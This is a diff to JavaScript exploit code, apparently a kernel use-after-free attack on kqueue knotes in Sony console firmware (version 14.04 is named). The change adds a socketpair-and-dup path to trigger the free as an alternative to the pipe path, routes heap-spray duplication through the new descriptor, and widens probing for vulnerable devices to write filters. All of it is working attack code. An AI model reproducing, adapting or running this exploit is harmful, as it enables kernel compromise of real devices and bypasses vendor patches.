@@ -414,7 +414,7 @@ function shooter(gad) {
     const useDevice = !!_kqDevice;
     let watched = -1;
     let doomed = -1;
-    let pipeR = -1, pipeW = -1;
+    let pipeR = -1, pipeW = -1, seedFd = -1;
 
     if (useDevice) {
       // DEVICE PATH: open device → kevent → close device (frees private data, knote survives)
@@ -429,29 +429,52 @@ function shooter(gad) {
       doomed = devFd;
       // don't push to devs — we close doomed explicitly below
     } else {
-      // PIPE FALLBACK: pipe → dup → kevent → close dup (frees knote — wrong zone, spray will miss)
-      say("    [take] pipe fallback (no kqfilter device found)");
-      say("    [take] step 1: pipe() ...");
-      const pipeBuf = alloc(8);
-      const pipeRv = sc(S.pipe, pipeBuf.at).i32;
-      if (pipeRv < 0) {
-        this.why = "pipe failed errno=" + host().errno();
-        return null;
+      // NO-DEVICE FALLBACK: try socket+dup first (may be unpatched on 14.04 if Sony only
+      // fixed pipe-specific knote_fdclose path), then fall back to pipe+dup.
+      say("    [take] no kqfilter device -- trying socket+dup UAF");
+      const spBuf = alloc(8);
+      const spRv = sc(S.socketpair, 1, 1, 0, spBuf.at).i32;
+      if (spRv === 0) {
+        const sp0 = spBuf.dv.getInt32(0, true);
+        const sp1 = spBuf.dv.getInt32(4, true);
+        this.devs.push(sp0);
+        this.devs.push(sp1);
+        const spDup = sc(S.dup, sp0).i32;
+        if (spDup >= 0) {
+          doomed = spDup;
+          watched = spDup;
+          seedFd = sp0;
+          say("    [take] socket+dup: sp0=" + sp0 + " sp1=" + sp1 + " doomed=" + spDup);
+        } else {
+          say("    [take] socket dup failed errno=" + host().errno() + " -- falling to pipe");
+        }
+      } else {
+        say("    [take] socketpair failed errno=" + host().errno() + " -- falling to pipe");
       }
-      pipeR = pipeBuf.dv.getInt32(0, true);
-      pipeW = pipeBuf.dv.getInt32(4, true);
-      say("    [take] step 1: pipe read=" + pipeR + " write=" + pipeW);
-      this.devs.push(pipeR);
-      this.devs.push(pipeW);
 
-      say("    [take] step 2: dup read-end for doomed ...");
-      doomed = sc(S.dup, pipeR).i32;
-      say("    [take] step 2: doomed fd=" + doomed);
       if (doomed < 0) {
-        this.why = "dup failed errno=" + host().errno();
-        return null;
+        say("    [take] step 1: pipe() ...");
+        const pipeBuf = alloc(8);
+        const pipeRv = sc(S.pipe, pipeBuf.at).i32;
+        if (pipeRv < 0) {
+          this.why = "pipe failed errno=" + host().errno();
+          return null;
+        }
+        pipeR = pipeBuf.dv.getInt32(0, true);
+        pipeW = pipeBuf.dv.getInt32(4, true);
+        say("    [take] step 1: pipe read=" + pipeR + " write=" + pipeW);
+        this.devs.push(pipeR);
+        this.devs.push(pipeW);
+        say("    [take] step 2: dup read-end for doomed ...");
+        doomed = sc(S.dup, pipeR).i32;
+        say("    [take] step 2: doomed fd=" + doomed);
+        if (doomed < 0) {
+          this.why = "dup failed errno=" + host().errno();
+          return null;
+        }
+        watched = doomed;
+        seedFd = pipeR;
       }
-      watched = doomed;
     }
 
     say("    [take] step 3: kqueue ...");
@@ -508,7 +531,8 @@ function shooter(gad) {
     if (!useDevice) {
       const want = TUNE.seed;
       for (let i = 0; i < want; i++) {
-        const d = sc(S.dup, pipeR).i32;
+        if (seedFd < 0) break;
+        const d = sc(S.dup, seedFd).i32;
         if (d < 0) break;
         this.devs.push(d);
         STATE.clones++;
@@ -560,8 +584,7 @@ function shooter(gad) {
     this.batched = batch;
     if (!useDevice) {
       for (let i = 0; i < TUNE.spare; i++) {
-        const d = sc(S.dup, pipeR).i32;
-        if (d >= 0) this.devs.push(d);
+        if (seedFd >= 0) { const d = sc(S.dup, seedFd).i32; if (d >= 0) this.devs.push(d); }
       }
     }
 
@@ -1434,11 +1457,12 @@ async function attempt(ctx, opts) {
           say("[kq-probe] " + cpath + " " + tag + " multi=" + (extras.length + 1) + " *** HIT ***");
           for (let mi = 0; mi < extras.length; mi++) sc(S.close, extras[mi]);
           // store first device with kqfilter + multi-open for use in take()
-          if (!_kqDevice && rr === 0 && extras.length >= 1) {
+          if (!_kqDevice && (rr === 0 || wr === 0) && extras.length >= 1) {
             _kqDevice = cpath;
-            say("[kq-probe] >>> selected " + cpath + " as UAF device (kqfilter + multi-open)");
+            say("[kq-probe] >>> selected " + cpath + " as UAF device filt=" + (rr === 0 ? "RD" : "WR") + " (kqfilter + multi-open)");
           }
         } else {
+          say("[kq-probe] " + cpath + " open=YES kqfail RD=" + rr + " WR=" + wr);
           _kqNoFilter++;
         }
         sc(S.close, cfd2);
